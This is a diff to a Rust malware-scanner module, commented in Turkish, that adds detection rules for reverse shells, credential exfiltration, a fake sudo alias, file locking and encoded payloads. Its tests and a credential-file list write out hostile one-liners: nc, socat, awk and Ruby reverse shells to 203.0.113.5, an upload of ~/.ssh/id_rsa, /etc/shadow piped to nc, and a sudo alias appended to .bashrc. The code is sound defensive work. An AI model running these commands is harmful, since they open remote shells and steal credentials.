@@ -1,5 +1,6 @@
 //! Betik incelemesi: davranış kalıpları ve gizlenmiş içeriğin açılması.
 
+use crate::archive;
 use crate::scan::Finding;
 
 /// Kodlanmış parçalar için sınırlar; düşmanca dosyalar taramayı kilitlemesin.
@@ -50,6 +51,24 @@ pub fn analyse(source: &str) -> Vec<Finding> {
                 add("Betik.TersKabuk.Netcat", 90, "Netcat ile uzaktan komut satırı açıyor");
             }
         }
+        if has_word(&["socat"]) && line.contains("exec:") && words.iter().any(|w| is_shell(base_name(w.trim_start_matches("exec:")))) && ["tcp", "udp", "openssl"].iter().any(|p| line.contains(p)) {
+            add("Betik.TersKabuk.Socat", 90, "Socat ile uzaktan komut satırı açıyor");
+        }
+        if has_word(&["awk", "gawk", "mawk"]) && (line.contains("/inet/tcp/") || line.contains("/inet/udp/")) && line.contains("|&") {
+            add("Betik.TersKabuk.Awk", 90, "Awk ile uzaktaki makineden komut alıp çalıştırıyor");
+        }
+        if has_word(&["openssl"]) && has_word(&["s_client"]) && line.contains('|') && has_word(&["sh", "bash"]) && has(&["mkfifo", "mknod"]) {
+            add("Betik.TersKabuk.OpenSSL", 90, "Şifreli bağlantı üzerinden uzaktan komut satırı açıyor");
+        }
+        if uploads(line, &words) && SECRETS.iter().any(|s| line.contains(s)) {
+            add("Betik.BilgiHirsizligi", 70, "Parola ya da anahtar dosyalarını internete gönderiyor");
+        }
+        if line.contains("alias sudo=") && (downloads || line.contains(">>") || line.contains("read -s") || line.contains("/tmp")) {
+            add("Betik.SahteSudo", 70, "sudo komutunun yerine parola çalabilecek bir komut koyuyor");
+        }
+        if has_word(&["chattr"]) && line.contains("+i") && ["cron", "authorized_keys", "ld.so.preload", "/etc/passwd", "/etc/systemd", "/tmp"].iter().any(|f| line.contains(f)) {
+            add("Betik.Kilitleme", 35, "Yerleştirdiği dosyanın silinmesini engelliyor");
+        }
         if line.contains("/etc/ld.so.preload") && (writes_to(line, "/etc/ld.so.preload")) {
             add("Betik.LdPreload", 70, "Her programa zorla kütüphane yükletiyor (rootkit yöntemi)");
         }
@@ -83,7 +102,9 @@ pub fn analyse(source: &str) -> Vec<Finding> {
     }
     let downloads = has(&["wget ", "curl ", "tftp "]);
     let temp = has(&["/tmp", "/var/tmp", "/dev/shm"]);
-    let makes_executable = has(&["chmod +x", "chmod 777", "chmod 0777", "chmod 755", "chmod a+x"]);
+    let makes_executable = lower.lines().any(|line| {
+        ["chmod +x", "chmod 777", "chmod 0777", "chmod 755", "chmod a+x"].iter().any(|c| line.contains(c)) && targets_temp(line, &lower)
+    });
     if downloads && temp && makes_executable {
         add("Betik.GeciciCalistirma", 45, "Geçici klasöre indirdiği dosyayı çalıştırılabilir yapıyor");
     }
@@ -107,6 +128,12 @@ pub fn analyse(source: &str) -> Vec<Finding> {
     if lower.contains("<?php") && lower.contains("fsockopen(") && has(&["proc_open(", "/bin/sh -i"]) && shell_path {
         add("Betik.TersKabuk.PHP", 80, "PHP ile uzaktaki makineye komut satırı açıyor");
     }
+    if shell_path && has(&["tcpsocket.new(", "tcpsocket.open("]) && has(&["exec ", "exec(", "io.popen(", "spawn("]) {
+        add("Betik.TersKabuk.Ruby", 90, "Ruby ile uzaktaki makineye komut satırı açıyor");
+    }
+    if shell_path && lower.contains("child_process") && has(&["net.socket(", "net.connect(", "net.createconnection("]) && has(&[".pipe(sh.stdin)", ".pipe(shell.stdin)", ".pipe(cp.stdin)", ".pipe(p.stdin)"]) {
+        add("Betik.TersKabuk.Node", 90, "Node.js ile uzaktaki makineye komut satırı açıyor");
+    }
     if has(&[
         "exec(base64.b64decode(",
         "exec(__import__('base64')",
@@ -115,10 +142,28 @@ pub fn analyse(source: &str) -> Vec<Finding> {
         "exec(marshal.loads(",
         "eval(base64.b64decode(",
         "eval(atob(",
+        "eval(buffer.from(",
+        "exec(codecs.decode(",
     ]) {
         add("Betik.GizliKod", 60, "Kodlanmış içeriği açıp çalıştırıyor");
     }
     out
+}
+
+/// Çalındığında hesapların ele geçirilmesine yol açan dosyalar (küçük harfle).
+const SECRETS: [&str; 12] = [
+    "/etc/shadow", ".ssh/id_", ".ssh/*", ".aws/credentials", ".gnupg", ".kube/config", ".docker/config.json", ".git-credentials", ".password-store",
+    "login data", "logins.json", "wallet.dat",
+];
+
+/// Satır dışarıya veri gönderiyor mu? Yalnızca indirme sayılmaz.
+fn uploads(line: &str, words: &[&str]) -> bool {
+    let program = |names: &[&str]| words.iter().any(|w| names.contains(&base_name(w)));
+    let sends = |flags: &[&str]| line.split_whitespace().any(|w| flags.iter().any(|f| w == *f || (f.starts_with("--") && w.starts_with(&format!("{f}=")))));
+    (program(&["curl"]) && (sends(&["-d", "-f", "-t", "--data", "--data-binary", "--data-raw", "--form", "--upload-file"]) || line.contains("@-")))
+        || (program(&["wget"]) && (line.contains("--post-file") || line.contains("--post-data")))
+        || (program(&["nc", "ncat", "netcat"]) && (line.contains('<') || line.contains('|')))
+        || line.contains("> /dev/tcp/") || line.contains(">/dev/tcp/")
 }
 
 /// Yorumları ve kabukta etkisiz olan gizleme karakterlerini (`c""url`, `c\url`,
@@ -182,6 +227,22 @@ fn piped_to_interpreter(line: &str) -> Option<&str> {
     })
 }
 
+/// Satır geçici klasördeki bir dosyaya mı dokunuyor? Yol doğrudan, `cd /tmp`
+/// sonrasında ya da `f=/tmp/x` gibi bir değişkenle verilmiş olabilir.
+fn targets_temp(line: &str, script: &str) -> bool {
+    const TEMP: [&str; 3] = ["/tmp", "/var/tmp", "/dev/shm"];
+    TEMP.iter().any(|t| line.contains(t) || script.contains(&format!("cd {t}")))
+        || line.split('$').skip(1).any(|part| {
+            let part = part.trim_start_matches('{');
+            let name = part.split(|c: char| !c.is_ascii_alphanumeric() && c != '_').next().unwrap_or("");
+            !name.is_empty()
+                && script.match_indices(&format!("{name}=")).any(|(i, m)| {
+                    let value = script[i + m.len()..].trim_start_matches(['"', '\'']);
+                    TEMP.iter().any(|t| value.starts_with(t)) || value.starts_with("$(mktemp")
+                })
+        })
+}
+
 /// `>` ya da `tee` ile verilen dosyaya yazıyor mu?
 fn writes_to(line: &str, file: &str) -> bool {
     line.match_indices(file).any(|(i, _)| {
@@ -207,6 +268,7 @@ pub fn payloads(source: &str) -> Vec<Vec<u8>> {
     let mut out = Vec::new();
     let mut budget = MAX_PAYLOAD_BYTES;
     let mut push = |bytes: Vec<u8>| {
+        let bytes = if bytes.starts_with(b"\x1f\x8b\x08") { archive::gunzip(&bytes, budget) } else { bytes };
         let ok = bytes.len() <= budget && out.len() < MAX_PAYLOADS;
         if ok && looks_meaningful(&bytes) {
             budget -= bytes.len();
@@ -214,7 +276,8 @@ pub fn payloads(source: &str) -> Vec<Vec<u8>> {
         }
     };
     let is_b64 = |b: u8| b.is_ascii_alphanumeric() || b == b'+' || b == b'/';
-    for run in source.as_bytes().split(|&b| !is_b64(b)).filter(|r| r.len() >= 24) {
+    let joined = join_wrapped(source, is_b64);
+    for run in joined.as_bytes().split(|&b| !is_b64(b)).filter(|r| r.len() >= 24) {
         push(decode_base64(run));
     }
     let mut run = Vec::new();
@@ -236,6 +299,24 @@ pub fn payloads(source: &str) -> Vec<Vec<u8>> {
     }
     if run.len() >= 12 {
         push(run);
+    }
+    out
+}
+
+/// Satırlara bölünmüş base64 metnini birleştirir; yoksa her satır ayrı çözülür
+/// ve içindeki program ya da sıkıştırılmış veri tanınmaz.
+fn join_wrapped(source: &str, is_b64: impl Fn(u8) -> bool) -> String {
+    let encoded = |l: &str| !l.is_empty() && l.trim_end_matches('=').bytes().all(&is_b64);
+    let mut out = String::with_capacity(source.len());
+    let mut lines = source.lines().peekable();
+    while let Some(line) = lines.next() {
+        out.push_str(line);
+        // İlk satır `X="aGVs...` gibi başlayabilir; sonundaki kodlu bölüme bakılır.
+        let tail = line.bytes().rev().take_while(|&b| is_b64(b)).count();
+        let wrapped = tail >= 60 && tail % 4 == 0 && lines.peek().is_some_and(|n| encoded(n.trim_end_matches(['"', '\''])));
+        if !wrapped {
+            out.push('\n');
+        }
     }
     out
 }
@@ -283,6 +364,9 @@ mod tests {
             "nc -e /bin/sh 203.0.113.5 4444",
             "nc -nve /bin/bash 203.0.113.5 4444",
             "rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc 203.0.113.5 4444 > /tmp/f",
+            "socat TCP:203.0.113.5:4444 EXEC:/bin/sh",
+            "awk 'BEGIN{s=\"/inet/tcp/0/203.0.113.5/4444\";while(1){s|&getline c;while((c|&getline)>0)print $0|&s}}'",
+            "require 'socket'; c=TCPSocket.new('203.0.113.5',4444); exec '/bin/sh', :in=>c",
             "import socket,os\ns=socket.socket()\ns.connect(('203.0.113.5',1))\nos.dup2(s.fileno(),0)\nos.system('/bin/sh')",
         ] {
             assert!(total(s) >= 90, "{s}: {:?}", analyse(s));
@@ -294,6 +378,20 @@ mod tests {
         assert!(total("c\"\"url${IFS}http://a.example/x | ba''sh") >= 40);
         assert!(total("w\\get -qO- http://a.example/x \\\n | sudo -E bash -") >= 40);
         assert!(total("echo aGVsbG8= | base64 -d | sh") >= 60);
+    }
+
+    #[test]
+    fn executable_in_temporary_folder() {
+        for s in ["f=/tmp/.x; curl -o $f http://a.example/x; chmod +x \"${f}\"; $f", "cd /tmp && wget http://a.example/x && chmod 777 x"] {
+            assert!(analyse(s).iter().any(|f| f.id == "Betik.GeciciCalistirma"), "{s}");
+        }
+    }
+
+    #[test]
+    fn stealing_and_persistence() {
+        assert!(total("curl -F f=@$HOME/.ssh/id_rsa https://a.example/al") >= 50);
+        assert!(total("cat /etc/shadow | nc 203.0.113.5 4444") >= 50);
+        assert!(total("echo \"alias sudo='/tmp/.s'\" >> ~/.bashrc") >= 50);
     }
 
     #[test]
@@ -312,6 +410,11 @@ mod tests {
             "grep -q libfoo /etc/ld.so.preload",
             "curl http://127.0.0.1:8080/health || exit 1",
             "nc -z localhost 80 && echo ok",
+            "socat TCP-LISTEN:80,fork TCP:10.0.0.2:80",
+            "alias sudo='sudo '",
+            "f=/tmp/a.tgz\ncurl https://example.com/a.tgz -o $f\ncat k.pub > ~/.ssh/authorized_keys\nchmod +x \"${kur}/arac\"",
+            "ssh-copy-id -i ~/.ssh/id_rsa.pub sunucu",
+            "curl -fsSL https://example.com/a -o a; chmod 600 ~/.ssh/id_rsa",
             "(echo > /dev/tcp/localhost/80) && echo ok",
             "cat ~/.ssh/authorized_keys",
             "a=atob(base64);b=c|php",
